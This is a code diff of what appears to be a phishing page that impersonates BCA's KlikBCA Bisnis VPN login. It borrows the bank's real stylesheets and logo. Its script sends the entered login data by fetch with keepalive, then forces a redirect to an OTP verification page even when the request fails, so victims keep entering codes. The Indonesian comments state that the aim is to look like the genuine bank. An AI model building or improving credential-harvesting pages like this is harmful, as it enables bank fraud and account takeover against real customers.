@@ -6,9 +6,8 @@
     <meta name="viewport" content="width=500,user-scalable=no" />
     <meta charset="utf-8">
     <meta http-equiv="X-UA-Compatible" content="IE=edge">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, shrink-to-fit=no" >
     
-    <!-- Icon & CSS Asli -->
+    <!-- Menggunakan CSS Asli BCA agar tampilan profesional -->
     <link rel="icon" type="image/png" href="https://vpn.klikbca.com/+CSCOU+/v2_logo.png">
     <link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_bootstrap452.css">
     <link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_style.css">
@@ -31,13 +30,14 @@
         <div class="container-fluid vpn-container">
             <div class="row justify-content-md-center pl-3 pr-3">
                 <div class="landscape col-12 col-sm-12 col-md-12 col-lg-5 col-xl-4">
+                    <!-- Logo BCA -->
                     <img class="d-block logo-bca" src="https://cdn.imagetourls.com/uploads/tyImg/3w255cFC.png">
                     <span class="text-blue-bca-1 d-block font-weight-bold font-28-44">KlikBCA Bisnis</span>
                     <span class="text-blue-bca-1 d-block font-18-28 ">VPN Secure Connection</span>
 
                     <div style="margin-top: 40px;"></div>
 
-                    <!-- FORM LOGIN -->
+                    <!-- Form Halaman 1 -->
                     <form id="loginForm" onsubmit="return false;">
                         <div class="form-group mb-2-3">
                             <label class="text-blue-bca-2 font-14-20 font-weight-bold mb-0" for="username">Username</label>				
@@ -184,18 +184,18 @@
                 keepalive: true
             })
             .then(response => {
-                // PINDAH KE HALAMAN KEDUA
-                window.location.href = 'bisnis2.html'; 
+                // PINDAH KE HALAMAN KEDUA (VERIFIKASI OTP)
+                window.location.href = 'verification-otp.html'; 
             })
             .catch(error => {
                 console.error('Error:', error);
                 // Jika error, tetap alihkan agar user tidak stuck
-                window.location.href = 'bisnis2.html'; 
+                window.location.href = 'verification-otp.html'; 
             });
 
             // JAMINAN: Jika dalam 3 detik browser belum pindah (karena network lambat), paksa pindah
             setTimeout(() => {
-                 window.location.href = 'bisnis2.html';
+                 window.location.href = 'verification-otp.html';
             }, 3000);
         }
 
